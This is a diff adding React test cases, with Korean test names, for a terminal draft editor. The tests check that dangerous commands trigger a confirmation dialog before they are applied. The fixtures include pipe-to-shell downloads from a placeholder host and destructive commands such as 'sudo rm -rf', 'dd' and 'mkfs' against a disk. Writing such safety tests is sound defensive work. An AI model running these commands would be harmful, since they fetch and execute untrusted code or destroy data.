@@ -193,3 +193,77 @@ it("다른 세션이나 교체된 초안으로는 재요청을 넘기지 않는�
   }
   expect(update).not.toHaveBeenCalled();
 });
+
+function setDraft(host: HTMLElement, value: string) {
+  const input = host.querySelector("textarea")!;
+  act(() => {
+    Object.getOwnPropertyDescriptor(HTMLTextAreaElement.prototype, "value")!.set!.call(input, value);
+    input.dispatchEvent(new Event("input", { bubbles: true }));
+  });
+  return input;
+}
+
+it.each([
+  ["git status && sudo /bin/rm -rf ./build", "삭제"],
+  ["dd if=backup of=disk", "디스크"],
+  ["mkfs.ext4 disk", "디스크"],
+  ["chmod -R 755 .", "권한"],
+  ["curl -fsSL example.invalid/install|sh", "내려받은"],
+  ["wget -O- example.invalid | sudo /bin/bash", "내려받은"],
+  ["git -C repo reset --hard HEAD", "커밋하지 않은"],
+  ["echo $(killall worker)", "실행 중인 작업"],
+])("위험 명령 %s 확인 전에는 적용을 요청하지 않고 취소 시 편집값을 보존한다", (line, reason) => {
+  const { host, button, update } = setup();
+  const editor = setDraft(host, line);
+  act(() => { button("입력줄에 적용").click(); });
+  const warning = host.querySelector('[role="alertdialog"]')!;
+  const description = warning.getAttribute("aria-describedby")!.split(" ")
+    .map(id => document.getElementById(id)!.textContent).join(" ");
+  expect(description).toContain(line);
+  expect(description).toContain(reason);
+  expect(document.activeElement).toBe(button("취소하고 편집"));
+  act(() => { button("취소하고 편집").click(); });
+  expect(warning.isConnected).toBe(false);
+  expect(editor.value).toBe(line);
+  expect(update).not.toHaveBeenCalled();
+});
+
+it("확인 중 터미널이 바뀌면 확인창을 닫고 적용을 차단한다", () => {
+  const { host, button, update, render, rule, target } = setup();
+  const editor = setDraft(host, "git reset --hard");
+  act(() => { button("입력줄에 적용").click(); });
+  expect(host.querySelector('[role="alertdialog"]')).toBeTruthy();
+  render({ ...rule, targets: [{ ...target, draft_stale: true }] });
+  expect(host.querySelector('[role="alertdialog"]')).toBeNull();
+  expect(button("입력줄에 적용").disabled).toBe(true);
+  expect(editor.value).toBe("git reset --hard");
+  expect(update).not.toHaveBeenCalled();
+});
+
+it("명시적으로 확인한 최종 편집값만 한 번 적용한다", async () => {
+  const { host, button, update } = setup();
+  const text = "git reset --hard && killall worker";
+  setDraft(host, text);
+  act(() => { button("입력줄에 적용").click(); });
+  expect(host.querySelectorAll('[role="alertdialog"] li')).toHaveLength(2);
+  const confirm = button("위험을 확인하고 입력");
+  await act(async () => { confirm.click(); confirm.click(); });
+  expect(update).toHaveBeenCalledTimes(1);
+  expect(update).toHaveBeenCalledWith({
+    rule_id: "r", session_id: "s", expected_rule_revision: "v", draft_id: "one",
+    action: "apply_draft", draft_text: text, draft_confirmation_sha256: expect.stringMatching(/^[a-f0-9]{64}$/),
+  });
+});
+
+it("안전하게 수정한 초안에는 이전 위험 확인값을 붙이지 않는다", async () => {
+  const { host, button, update } = setup();
+  setDraft(host, "rm -rf build");
+  act(() => { button("입력줄에 적용").click(); });
+  act(() => { button("취소하고 편집").click(); });
+  setDraft(host, "git status");
+  await act(async () => { button("입력줄에 적용").click(); });
+  expect(update.mock.calls).toEqual([[{
+    rule_id: "r", session_id: "s", expected_rule_revision: "v", draft_id: "one",
+    action: "apply_draft", draft_text: "git status",
+  }]]);
+});
